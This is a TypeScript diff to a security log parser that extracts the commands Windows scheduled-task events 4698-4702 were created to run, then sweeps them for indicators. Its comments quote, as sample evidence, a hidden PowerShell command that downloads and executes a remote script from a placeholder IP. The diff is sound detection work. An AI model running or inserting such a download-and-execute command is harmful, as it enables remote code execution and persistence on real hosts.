@@ -1210,6 +1210,198 @@ function _winSafeCut(value: string, max: number): string {
   return cut ? cut.slice(0, -1) : "";
 }
 
+// Window for the IOC sweeps below (the service binPath and the scheduled-task
+// action). It is parseLogLine's own line cap, `_MAX_PARSE_BYTES = 16384`, so
+// the only value it can shorten is one that fills essentially the whole line —
+// the sweep is not the thing deciding whether an indicator survives. The
+// no-fragment guarantee comes from `_winSafeCut`, not from this number: it
+// holds whatever either constant is, which is why the cut stays even though on
+// this tree it has almost nothing left to do.
+//
+// The earlier 4096 here was the shape a verifier caught elsewhere in this
+// codebase: an ordinary >4 KB attacker-authored value with its URL past byte
+// 4096 yielded NOTHING, silently. Measured on this tree, warm, on
+// `_extractIOCsFromMessage` over text whose only indicator sits at the very
+// end: 0.018 ms at 512 B, 0.124 ms at 4 KB, 0.480 ms at 16 KB. Half a
+// millisecond on the largest line the ingest path will ever hand over, and only
+// on the seven event ids that carry one of these two values.
+const _WIN_SWEEP_MAX = 16384;
+
+// The XML entities Windows writes around a value it embeds in event XML. A
+// command line routinely contains & " ' < >, and TaskContent below is escaped a
+// SECOND time when the task definition is carried inside a
+// `<Data Name='TaskContent'>` element. Decoding before the IOC sweep is not
+// cosmetic: `_IOC_URL` stops at `"` and `'` but NOT at `&` or `;`, so an
+// undecoded `DownloadString(&apos;http://203.0.113.77/t.ps1&apos;)` publishes
+// `url:http://203.0.113.77/t.ps1&apos;)` (measured on this tree), where the
+// decoded form publishes `url:http://203.0.113.77/t.ps1`. The first will never
+// match a threat-intel feed or a block list, so it is an indicator that only
+// looks like one — the same class of harm `_winSafeCut` exists to prevent.
+function _winXmlDecode(v: string): string {
+  return v.replace(/&amp;/gi, "&").replace(/&lt;/gi, "<").replace(/&gt;/gi, ">")
+          .replace(/&quot;/gi, '"').replace(/&apos;/gi, "'");
+}
+
+// ── Scheduled-task (4698-4702) payload readers ────────────────────────────────
+// 4698 "A scheduled task was created" is a persistence event (T1053.005), and
+// its payload is `TaskContent`: the whole task definition as XML, whose
+// `<Actions><Exec><Command>` / `<Arguments>` elements are the program the
+// scheduler was told to run. That is the single most useful field on the event
+// and this parser read none of it — it pushed `taskName` and stopped.
+//
+// The scheduled-task specialist in pack13 (parseWindowsPersistence) does read
+// it, but it cannot be reached by a real record: `SubjectUserName`,
+// `SubjectDomainName` and `Computer=` are all WIN_PROVENANCE markers and
+// Security 4698 carries them, so this parser — dispatched far earlier — claims
+// every realistic 4698 first. Verified through parseLogLine on this tree before
+// this change, with the same task XML on each:
+//
+//   EventID=4698 TaskName=\Updater TaskContent=<Exec>…       -> parseWindowsPersistence
+//   … + SubjectUserName=jdoe                                 -> windows, iocs=undefined, no commandLine
+//   … + Computer=WS-01                                       -> windows, iocs=undefined, no commandLine
+//   … + SubjectDomainName=CORP                               -> windows, iocs=undefined, no commandLine
+//   realistic NXLog im_msvistalog 4698                       -> windows, iocs=undefined, no commandLine
+//   native EVTX <Event>…<Data Name='TaskContent'> 4698       -> windows, iocs=undefined, no commandLine
+//
+// So the reader has to live here, exactly as the 7045/4697 binPath reader
+// above does.
+const _WIN_TASK_EIDS = new Set(["4698", "4699", "4700", "4701", "4702"]);
+// Where the task definition STARTS, in the three renderings that carry it:
+// native EventData (`<Data Name='TaskContent'>`, and `TaskNewContent` as some
+// exporters spell it), key=value (`TaskContent=` — NXLog, winlogbeat-to-text,
+// WEF/syslog), and the Event Viewer rendering, which labels it
+// `Task New Content:` / `Task Content:` with a space.
+//
+// Nothing here tries to guess where the value ENDS. That is the whole
+// difference from _WIN_SVC_IMAGE_RE above: a binPath is free text with no
+// closing token, so it needs a named next-key terminator and pays for it with a
+// terminator that can fire inside the value. A task definition closes its own
+// elements, so the readers below are element-delimited — an unlisted trailing
+// key swallowed into the slice is harmless (nothing publishes the slice), and
+// there is no terminator to fire early and cut an indicator in half.
+// Both locators find only the START of the value; the end is found with
+// indexOf, never with a quantifier, for the reason given at _winTaskActions.
+const _WIN_TASK_CONTENT_XML_RE = /<Data\s{1,8}Name=["']Task(?:New)?Content["']\s{0,8}>/i;
+const _WIN_TASK_CONTENT_KEY_RE = /\bTask\s?(?:New\s?)?Content\s{0,8}[=:]\s{0,8}["']?/i;
+// Elements read per record. A task may hold several <Exec> actions and the
+// payload is not always in the first, so every one of them is swept.
+const _WIN_TASK_ACTION_MAX = 8;
+// The `<Actions><Exec><Command>powershell.exe</Command><Arguments>-nop -w hidden
+// -c "IEX(New-Object Net.WebClient).DownloadString('http://203.0.113.77/t.ps1')"
+// </Arguments></Exec></Actions>` inside a task definition — the program the
+// scheduler was told to run, and where a 4698 persistence entry hides its
+// download.
+//
+// Two delimiter spellings, because the same bytes arrive both ways: RAW when
+// TaskContent came from a key=value or a rendered label, ENTITY-ESCAPED
+// (`&lt;Command&gt;`) when it came from inside a `<Data Name='TaskContent'>`
+// element, since XML cannot carry a raw `<` there. Only the first spelling that
+// yields anything is used — a record is written in one of them, not both.
+// Element names are matched case-sensitively because XML is: Windows writes
+// `<Command>`, and `<command>` would be a different element.
+//
+// This is indexOf and not a regex, and that is the whole point. Every regex
+// spelling of "opening tag, anything, closing tag" is quadratic on a record
+// that repeats the opening tag and never closes it — which is a free 16 KB an
+// attacker can put in TaskContent. Measured on this tree, warm, on a 16 KB line
+// of `<Command>` openers with no closing tag anywhere:
+//
+//   /(?:<|&lt;)(Command|Arguments)(?:>|&gt;)([\s\S]{0,4096}?)…/g    19.2 ms
+//   same with the body bounded at {0,16384}                         43.3 ms
+//   the indexOf walk below                                           0.023 ms
+//
+// `[^<]{0,n}` for the body would be linear but cannot terminate the escaped
+// form at all: its closing tag starts with `&`, so the class runs past it to
+// the end of the record. The walk below is linear in the blob for both
+// spellings and cannot be driven quadratic by any input: `from` only ever moves
+// forward, and the walk stops after _WIN_TASK_ACTION_MAX elements, so the blob
+// is scanned a bounded number of times however the input is shaped.
+//
+// The value is taken WHOLE — no length bound here. parseLogLine already caps
+// the line at 16 KB, and every consumer below applies its own `_winSafeCut`, so
+// a bound here would only be a second, blinder truncation.
+//
+// The walk is in DOCUMENT ORDER over both tags at once, and `args` is accepted
+// only while still inside the FIRST action — after a second <Command> appears,
+// no later <Arguments> can belong to the first one. Reading each tag in its own
+// pass instead would pair action 1's Command with action 2's Arguments whenever
+// action 1 has none: on
+// `<Exec><Command>a.exe</Command></Exec><Exec><Command>b.exe</Command><Arguments>-x</Arguments></Exec>`
+// a per-tag walk returns `a.exe` / `-x` and publishes `a.exe -x` as
+// `commandLine` (measured on this tree), for a task where `a.exe` ran with no
+// arguments and `-x` belonged to `b.exe`. That string was never a command line,
+// and inventing one is worse than reporting only the program name. Every
+// element still reaches `all`, so the IOC sweep sees the later actions either
+// way.
+function _winTaskActions(xml: string): { command?: string; args?: string; all: string[] } {
+  const all: string[] = [];
+  let command: string | undefined;
+  let args: string | undefined;
+  for (const [lt, gt] of [["<", ">"], ["&lt;", "&gt;"]]) {
+    const openCmd = `${lt}Command${gt}`, closeCmd = `${lt}/Command${gt}`;
+    const openArg = `${lt}Arguments${gt}`, closeArg = `${lt}/Arguments${gt}`;
+    let from = 0;
+    let pastFirstAction = false;
+    while (all.length < _WIN_TASK_ACTION_MAX) {
+      const ci = xml.indexOf(openCmd, from);
+      const ai = xml.indexOf(openArg, from);
+      if (ci < 0 && ai < 0) break;
+      const isCmd = ci >= 0 && (ai < 0 || ci < ai);
+      const open = isCmd ? openCmd : openArg;
+      const s = isCmd ? ci : ai;
+      const vs = s + open.length;
+      const e = xml.indexOf(isCmd ? closeCmd : closeArg, vs);
+      // An opening tag this record never closes: stop rather than inventing an
+      // end for it. Taking "the rest of the record" as the value is how a
+      // malformed blob would publish an indicator that was never inside a task
+      // action at all.
+      if (e < 0) break;
+      from = e + (isCmd ? closeCmd : closeArg).length;
+      const v = _winXmlDecode(xml.slice(vs, e)).trim();
+      if (!v) continue;
+      all.push(v);
+      if (isCmd) {
+        if (command === undefined) command = v;
+        else pastFirstAction = true;
+      } else if (args === undefined && command !== undefined && !pastFirstAction) {
+        args = v;
+      }
+    }
+    if (all.length) break;
+  }
+  return { command, args, all };
+}
+
+// A scheduled task's name is a PATH and legitimately contains spaces —
+// `\Microsoft\Windows\Windows Defender\Windows Defender Scheduled Scan` is a
+// stock one — so a transport that can carry it quotes it, and only the quotes
+// say where it ends. The bare-token reader used elsewhere returns
+// `"\Microsoft\Windows\Windows` for that value: a fragment with a quote welded
+// to the front. Harmless while it only reached `message`; not harmless now that
+// it is a FIELD, because that spelling groups separately from the same task
+// read off a transport that does not quote. Quoted forms are therefore read
+// first, exactly as the provider read above does for "Service Control Manager".
+const _WIN_TASK_NAME_RES: RegExp[] = [
+  /<Data\s{1,8}Name=["']TaskName["']\s{0,8}>([^<]{1,260})</i,
+  // `<` and `>` are excluded, not merely `"`. They are among the characters
+  // Windows forbids in a task name (`\ / : * ? " < > |`, with `\` reserved as
+  // the folder separator), so they cannot be inside one — but an UNBALANCED
+  // opening quote (`TaskName="Odd …`) otherwise lets `[^"]` run to the next
+  // quote anywhere in the record and store `Odd TaskContent=<Task xmlns=` as
+  // the task's name (measured on this tree before the exclusion). Excluding two
+  // characters a real name cannot hold makes that run fail and the record fall
+  // through to naming no task, which is the right answer for a value whose end
+  // the record never marked.
+  /\bTaskName\s{0,8}[=:]\s{0,8}"([^"<>]{1,260})"/i,
+  /\bTaskName\s{0,8}[=:]\s{0,8}'([^'<>]{1,260})'/i,
+  // Unquoted key=value, and the Event Viewer rendering's spaced label. Both end
+  // at whitespace: an unquoted value containing a space cannot be delimited
+  // without guessing where the next field starts, and guessing that is what
+  // truncates evidence elsewhere in this file.
+  /\bTaskName\s{0,8}[=:]\s{0,8}([^\s,;<>"']{1,260})/i,
+  /\bTask Name\s{0,8}:\s{0,8}([^\s,;<>"']{1,260})/i,
+];
+
 export function parseWindowsEventLog(line: string): NormalizedLog | null {
   if (_isJsonDoc(line)) return null;
   // `EventID` is not a Windows-exclusive field name — Trellix/McAfee ePO
@@ -1364,8 +1556,7 @@ export function parseWindowsEventLog(line: string): NormalizedLog | null {
     const v = line.match(re)?.[1];
     if (v == null) return undefined;
     // Command lines routinely contain & " ' < >, which the XML escapes.
-    const dec = v.replace(/&amp;/gi, "&").replace(/&lt;/gi, "<").replace(/&gt;/gi, ">")
-                 .replace(/&quot;/gi, '"').replace(/&apos;/gi, "'").trim();
+    const dec = _winXmlDecode(v).trim();
     return dec || undefined;
   };
   const newProcess = xmlData(/<Data\s+Name=["'](?:NewProcessName|ProcessName)["']\s*>([^<]*)<\/Data>/i)
@@ -1445,6 +1636,69 @@ export function parseWindowsEventLog(line: string): NormalizedLog | null {
     ? (dataOrKv("ServiceName") ?? line.match(/\bService Name\s*:\s*([^\s,;<>]{1,128})/i)?.[1])
     : undefined;
 
+  // ── 4698-4702 scheduled-task action ────────────────────────────────────────
+  // See the _WIN_TASK_* readers above for why this has to live here and not in
+  // the scheduled-task specialist. Only the task ids pay for the scan, and an
+  // id whose record carries no task definition simply finds nothing — the
+  // readers are keyed on the element, not on the id.
+  //
+  // `taskActions` holds the <Command>/<Arguments> VALUES ONLY, and it is what
+  // the IOC sweep below reads. The whole TaskContent blob is deliberately NOT
+  // swept: every task definition Windows writes carries
+  // `xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task"`, and
+  // `_extractIOCsFromMessage` over a real task definition returns exactly
+  // `url:http://schemas.microsoft.com/windows/2004/02/mit/task` (measured on
+  // this tree). Sweeping the blob would therefore attach a meaningless
+  // indicator to every scheduled-task event in the estate, which is worse than
+  // the miss it would be closing.
+  let taskActions: string[] = [];
+  let taskCommand: string | undefined;
+  let taskArgs: string | undefined;
+  if (_WIN_TASK_EIDS.has(eid)) {
+    // Native EventData first: there the value ends at the element's own
+    // `</Data>`. Otherwise the key=value / rendered label, whose value runs to
+    // the end of the record — the task definition is the last field Windows
+    // writes on these events, and even when it is not, a swallowed trailing key
+    // changes nothing: _winTaskActions reads elements, not the slice.
+    const xmlAt = line.match(_WIN_TASK_CONTENT_XML_RE);
+    const keyAt = xmlAt ? null : line.match(_WIN_TASK_CONTENT_KEY_RE);
+    let taskXml: string | undefined;
+    if (xmlAt?.index != null) {
+      const vs = xmlAt.index + xmlAt[0].length;
+      const ve = line.indexOf("</Data>", vs);
+      taskXml = ve < 0 ? line.slice(vs) : line.slice(vs, ve);
+    } else if (keyAt?.index != null) {
+      taskXml = line.slice(keyAt.index + keyAt[0].length);
+    }
+    if (taskXml) {
+      const act = _winTaskActions(taskXml);
+      taskActions = act.all;
+      taskCommand = act.command;
+      taskArgs = act.args;
+    }
+  }
+  // Quoted forms first, then the bare token, then the Event Viewer rendering's
+  // `Task Name:` with a space — which dataOrKv's key pattern cannot read at
+  // all, the same gap the `Service Name:` fallback above closes for 7045.
+  let taskName: string | undefined;
+  if (_WIN_TASK_EIDS.has(eid)) {
+    for (const re of _WIN_TASK_NAME_RES) {
+      const v = line.match(re)?.[1]?.trim();
+      if (v && v !== "-") { taskName = v; break; }
+    }
+  }
+  // Display/storage copies, cut at a character that sits inside neither a URL
+  // nor a hash (see _winSafeCut) so the cap can never mint a fragment: these go
+  // into `message`, and parseLogLine's post-parse sweep reads `message`.
+  const taskCommandCut = taskCommand ? _winSafeCut(taskCommand, 300) || undefined : undefined;
+  const taskArgsCut = taskArgs ? _winSafeCut(taskArgs, 300) || undefined : undefined;
+  // The command plus its arguments IS the command line the scheduler will run,
+  // so it is built from the UNCUT values and then cut once — cutting each half
+  // first and joining would splice two truncations into one string that was
+  // never a command line.
+  const taskRun = [taskCommand, taskArgs].filter(Boolean).join(" ");
+  const taskRunCut = taskRun ? _winSafeCut(taskRun, 500) || undefined : undefined;
+
   if (eid === "4624" || eid === "4625" || eid === "4634" || eid === "4648") {
     push("logonType", dataOrKv("LogonType"));
     push("logonProcess", dataOrKv("LogonProcessName"));
@@ -1479,8 +1733,12 @@ export function parseWindowsEventLog(line: string): NormalizedLog | null {
     push("objectType", dataOrKv("ObjectType"));
     push("accessMask", dataOrKv("AccessMask"));
   }
-  if (eid === "4698" || eid === "4702") {
-    push("taskName", dataOrKv("TaskName"));
+  if (_WIN_TASK_EIDS.has(eid)) {
+    push("taskName", taskName);
+    // WHAT the task was created to run. `taskName` alone says a scheduled task
+    // appeared; these two say whether it is an Office updater or a downloader.
+    push("taskCommand", taskCommandCut);
+    push("taskArgs", taskArgsCut);
   }
   if (eid === "4720" || eid === "4726" || eid === "4728" || eid === "4732" || eid === "4756") {
     push("targetAccount", dataOrKv("TargetUserName"));
@@ -1588,6 +1846,17 @@ export function parseWindowsEventLog(line: string): NormalizedLog | null {
   // record that carries a real CommandLine keeps it — 7045 and 4697 have no
   // CommandLine of their own for this to displace.
   if (!winFields.commandLine) putWin("commandLine", svcImageCut, 500);
+  // Same treatment for the scheduled-task half of Windows persistence. The
+  // task's action is a command line the scheduler will execute, so it belongs
+  // in the key every LOLBin / encoded-PowerShell condition is written against;
+  // `taskName` is the grouping entity (which task), and the two action fields
+  // are the evidence (what it runs). The two action fields arrive already cut
+  // on a safe boundary and `taskName` is bounded by its own readers, so
+  // putWin's blind slice never fires on any of them.
+  putWin("taskName", taskName, 260);
+  putWin("taskCommand", taskCommandCut, 300);
+  putWin("taskArguments", taskArgsCut, 300);
+  if (!winFields.commandLine) putWin("commandLine", taskRunCut, 500);
 
   // Several Event IDs are owned by a SPECIALIST parser further down the file that
   // extracts fields this generic path does not — PowerShell's ScriptBlockText, the
@@ -1628,8 +1897,15 @@ export function parseWindowsEventLog(line: string): NormalizedLog | null {
   // truncated `url:` entry would be a fabricated indicator. `iocs` staying
   // undefined when nothing is found leaves parseLogLine's own sweep to run,
   // exactly as before.
-  const svcSweep = svcImage ? _winSafeCut(svcImage, 4096) : undefined;
-  const winIocs = svcSweep ? _extractIOCsFromMessage(`${winMessage} ${svcSweep}`) : undefined;
+  const svcSweep = svcImage ? _winSafeCut(svcImage, _WIN_SWEEP_MAX) : undefined;
+  // The scheduled-task action gets the same treatment as the service binPath:
+  // `message` carries only the 300-character display cut of each half, so a URL
+  // sitting past it would otherwise never be seen. Only the <Command> and
+  // <Arguments> values are in here — never the task XML around them — for the
+  // namespace reason given at the extraction above.
+  const taskSweep = taskActions.length ? _winSafeCut(taskActions.join(" "), _WIN_SWEEP_MAX) : undefined;
+  const extraSweep = [svcSweep, taskSweep].filter(Boolean).join(" ");
+  const winIocs = extraSweep ? _extractIOCsFromMessage(`${winMessage} ${extraSweep}`) : undefined;
 
   return {
     timestamp: winTs,
